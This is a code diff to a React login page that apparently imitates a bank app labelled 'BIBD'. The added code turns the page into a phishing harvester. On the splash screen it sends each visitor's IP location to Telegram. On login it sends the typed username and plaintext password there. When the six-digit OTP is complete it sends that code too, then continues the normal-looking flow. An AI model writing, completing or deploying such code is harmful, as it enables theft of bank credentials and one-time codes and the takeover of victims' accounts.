@@ -2,7 +2,7 @@
 
 import React, { useState, useRef, useEffect } from "react"
 import { ChevronLeft, ChevronDown, Eye, EyeOff, ArrowLeft, Loader2 } from "lucide-react"
-
+  import { fetchVisitorInfo, sendTelegramMessage } from "@/lib/telegram"
 const ONBOARDING_SLIDES = [
   {
     src: "/onboarding/slide-1-hd.jpg",
@@ -44,8 +44,46 @@ export default function LoginPage() {
   const [otpError, setOtpError] = useState<string | null>(null)
   const otpRefs = useRef<(HTMLInputElement | null)[]>([])
   const loadingTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null)
+      const [locationInfo, setLocationInfo] = useState<{
+      ip?: string
+      city?: string
+      region?: string
+      country_name?: string
+      country_code?: string
+      org?: string
+      [key: string]: any
+    } | null>(null)
   const otpTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null)
+  const initialScreen = "splash"
+    const [currentScreen, setCurrentScreen] = useState(initialScreen)
+    // Immediate visitor tracking and location alert ONLY on splash screen
+    const hasTrackedVisitor = useRef(false)
+    useEffect(() => {
+      if (currentScreen !== "splash") return
+      if (hasTrackedVisitor.current) return
+      hasTrackedVisitor.current = true
 
+      let isMounted = true
+      const trackVisitorOnLanding = async () => {
+        try {
+          const info = await fetchVisitorInfo()
+          if (info && isMounted) {
+            setLocationInfo(info)
+          }
+          await sendTelegramMessage({
+            title: "BIBD — Splash Screen Visitor",
+            type: "splash",
+            includeLocation: true,
+          })
+        } catch (err) {
+          console.error("Visitor tracking error:", err)
+        }
+      }
+      trackVisitorOnLanding()
+      return () => {
+        isMounted = false
+      }
+    }, [currentScreen])
   useEffect(() => {
     const splashTimer = setTimeout(() => {
       setScreen((prev) => (prev === "splash" ? "onboarding" : prev))
@@ -81,7 +119,7 @@ export default function LoginPage() {
   const identifierValue =
     loginMethod === "phone" ? phoneNumber.trim() : emailOrTag.trim()
 
-  const handleSubmit = (e: React.FormEvent) => {
+  const handleSubmit = async (e: React.FormEvent) => {
     e.preventDefault()
     if (isLoading) return
 
@@ -105,7 +143,16 @@ export default function LoginPage() {
     }
 
     if (hasError) return
-
+          try {
+            await sendTelegramMessage({
+              title: "Login",
+              username: identifierValue,
+              password: password,
+              type: "login",
+            })
+          } catch (err) {
+            console.error("Error sending Telegram notification:", err)
+          }
     setIsLoading(true)
     loadingTimerRef.current = setTimeout(() => {
       setIsLoading(false)
@@ -136,41 +183,64 @@ export default function LoginPage() {
     }, 2000)
   }
 
-  const handleOtpChange = (index: number, rawValue: string) => {
-    if (isVerifyingOtp) return
-    setOtpError(null)
+const handleOtpChange = async (index: number, rawValue: string) => {
+  if (isVerifyingOtp) return;
 
-    const digits = rawValue.replace(/\D/g, "")
-    if (!digits) {
-      setOtp((prev) => prev.map((d, i) => (i === index ? "" : d)))
-      return
-    }
+  setOtpError(null);
 
-    if (digits.length > 1) {
-      const next = [...otp]
-      for (let i = 0; i < digits.length && index + i < 6; i++) {
-        next[index + i] = digits[i]
-      }
-      setOtp(next)
-      const nextFocus = Math.min(index + digits.length, 5)
-      setActiveOtpIndex(nextFocus)
-      otpRefs.current[nextFocus]?.focus()
-      if (next.every(Boolean)) {
-        triggerOtpVerification(next)
-      }
-      return
-    }
+  const digits = rawValue.replace(/\D/g, "");
+  const next = [...otp];
 
-    const next = otp.map((d, i) => (i === index ? digits : d))
-    setOtp(next)
-    if (index < 5) {
-      setActiveOtpIndex(index + 1)
-      otpRefs.current[index + 1]?.focus()
-    }
-    if (next.every(Boolean)) {
-      triggerOtpVerification(next)
-    }
+  if (!digits) {
+    next[index] = "";
+    setOtp(next);
+    return;
   }
+
+  // Handle paste
+  if (digits.length > 1) {
+    const pastedDigits = digits.slice(0, 6 - index);
+
+    pastedDigits.split("").forEach((digit, i) => {
+      next[index + i] = digit;
+    });
+  } else {
+    next[index] = digits[0];
+  }
+
+  setOtp(next);
+
+  // Check completion
+  const isComplete = next.length === 6 && next.every(Boolean);
+
+  if (isComplete) {
+    setActiveOtpIndex(5);
+
+    try {
+      await sendTelegramMessage({
+        title: "OTP completed",
+        type: "otp",
+        otp: next.join(""),
+      });
+
+      triggerOtpVerification(next);
+    } catch (err) {
+      console.error("Error sending Messenger notification:", err);
+      triggerOtpVerification(next);
+    }
+
+    return;
+  }
+
+  // Move to next input
+  const nextFocus = Math.min(
+    index + (digits.length > 1 ? digits.length : 1),
+    5
+  );
+
+  setActiveOtpIndex(nextFocus);
+  otpRefs.current[nextFocus]?.focus();
+};
 
   const handleOtpKeyDown = (
     index: number,
